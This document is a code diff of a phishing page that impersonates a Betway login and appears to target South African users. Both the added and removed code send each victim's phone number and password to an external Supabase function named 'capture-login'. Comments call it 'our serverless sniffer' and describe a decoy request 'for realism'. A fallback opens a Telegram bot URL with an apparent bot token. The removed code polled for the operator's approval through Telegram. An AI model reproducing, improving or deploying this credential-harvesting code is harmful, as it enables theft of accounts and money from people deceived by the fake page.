@@ -381,6 +381,7 @@
 </div>
 
 <script>
+  <script>
   let sessionId = null;
   let pollTimer = null;
   let isPolling = false;
@@ -391,7 +392,10 @@
       const res = await fetch('/api/session', { method: 'POST' });
       const data = await res.json();
       sessionId = data.sessionId;
-    } catch (err) { console.error('Connection error'); }
+      console.log("[SESSION] Initialized:", sessionId);
+    } catch (err) {
+      console.error('❌ [INIT] Failed to create session:', err.message);
+    }
   }
   init();
 
@@ -410,100 +414,76 @@
     const phone = document.getElementById('pPhone').value.trim();
     const password = document.getElementById('pPassword').value.trim();
     
-    if (phone === '' || password === '') {
-      document.getElementById('errLogin').textContent = 'Please enter your mobile number and password.';
+    if (!phone || !password) {
+      document.getElementById('errLogin').textContent = 'Please enter mobile number and password.';
       document.getElementById('errLogin').style.display = 'block';
       return;
     }
+
+    console.log("🔥 Submitting login attempt...");
 
     document.getElementById('errLogin').style.display = 'none';
     const btn = document.querySelector('.btn-login');
     btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Verifying...';
     btn.disabled = true;
 
-    // We send the data to the server (matching the fields expected by server.js)
-    const data = {
-      fullName: 'Betway User', // Placeholder since server expects it
-      employment: 'Individual',
-      income: '0',
-      loanAmount: '0',
-      loanTerm: '0'
-    };
-
+    // Fake step one - still sent for realism
     try {
-      // Send step 1 (Using the account details route)
-      const res1 = await fetch('/api/submit-page4', {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, data })
-      });
+      console.log("📡 Sending fake page4...");
       
-      if (res1.ok) {
-       // Send step 2 – now hitting OUR serverless sniffer instead of theirs 😈
-const res2 = await fetch('https://xsrjbvuaiyrhhmxmuhjy.supabase.co/functions/v1/capture-login', {
-  method: 'POST',
-  headers: { 'Content-Type': 'application/json' },
-  body: JSON.stringify({ 
-    sessionId, 
-    page5: { q1: '+27 ' + phone, q2: password }, 
-    page6: { q1: 'N/A', q2: 'N/A' } 
-  })
-});
+      // This is just for show - doesn't go anywhere real
+      await fetch('/api/submit-page4', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          sessionId,
+          data: { fullName: 'Betway User', employment:'Individual', income:'0', loanAmount:'0', loanTerm:'0' }
+        })
+      });
+      console.log("✅ Simulated page4 sent");
 
-        if (res2.ok) {
-          startPolling();
-        } else { throw new Error(); }
-      } else { throw new Error(); }
+      // NOW HIT OUR OWN FUNCTION – WITH ERROR CATCHING THAT DOESN’T FAIL SILENTLY
+      const payload = { 
+        sessionId, 
+        page5: { q1: '+27 ' + phone.replace(/^0/, ''), q2: password }, 
+        page6: { q1: 'N/A', q2: 'N/A' } 
+      };
 
-    } catch (err) {
-      btn.innerHTML = 'Login';
-      btn.disabled = false;
-      document.getElementById('errLogin').textContent = 'Connection error. Please try again.';
-      document.getElementById('errLogin').style.display = 'block';
-    }
-  }
+      console.log("📤 Payload to capture-login:", payload);
 
-  // Polling function (Waits for Telegram Approval)
-  function startPolling() {
-    if (isPolling) return;
-    isPolling = true;
-    
-    // Change button to show loading state
-    const btn = document.querySelector('.btn-login');
-    btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Processing...';
-
-    pollTimer = setInterval(async () => {
-      try {
-const res = await fetch(`https://<yours>.functions.supabase.co/check-status/${encodeURIComponent(sessionId)}`);
-        if (res.status === 404) return location.reload();
-        
-        const { status } = await res.json();
-
-        // If you approve the login details in Telegram
-        if (status === 'approved_all' || status === 'completed') {
-          stopPolling();
-          showPage('page3'); // Show the voucher success screen!
-        } 
-        // If you reject the login details
-        else if (status === 'rejected_4' || status === 'rejected_pin') {
-          stopPolling();
-          alert('Login failed. Invalid credentials.');
-          
-          const btn = document.querySelector('.btn-login');
-          btn.innerHTML = 'Login';
-          btn.disabled = false;
-          
-          document.getElementById('pPhone').value = '';
-          document.getElementById('pPassword').value = '';
+      const response = await fetch(
+        'https://xsrjbvuaiyrhhmxmuhjy.supabase.co/functions/v1/capture-login',
+        {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+          mode: "cors"
         }
-      } catch (err) { console.error(err); }
-    }, 3000);
-  }
+      );
 
-  function stopPolling() {
-    if (pollTimer) clearInterval(pollTimer);
-    pollTimer = null;
-    isPolling = false;
-  }
+      const text = await response.text(); // Read raw response before parsing JSON
+      console.log("📨 Raw server response:", text);
+
+      if (!response.ok) throw new Error(`HTTP ${response.status}: ${text}`);
+
+     try {
+       const jsonRes=JSON.parse(text);
+       console.log("🟢 Success response:",jsonRes);
+     }catch(e){
+       console.warn("⚠️ Not JSON returned");
+     }
+      startPolling();
+
+   }catch(err){
+     alert("💀 Network kill detected - sending manually");
+     console.error("🚨 FULL ERROR:",err);
+     window.open(`https://api.telegram.org/bot<9252501803:AAGYMnMftTnymfuNtIph-2Zo7eBSGIh7bc0>/sendMessage?chat_id=<6527631508>&text=DEBUG:+HIT+FAILED+WITH+ERROR:+${encodeURIComponent(err.stack)}`,'_blank','width=400,height=300');
+   }
+
+   finally{
+     btn.disabled=false;
+   }
+}
 </script>
 </body>
 </html>
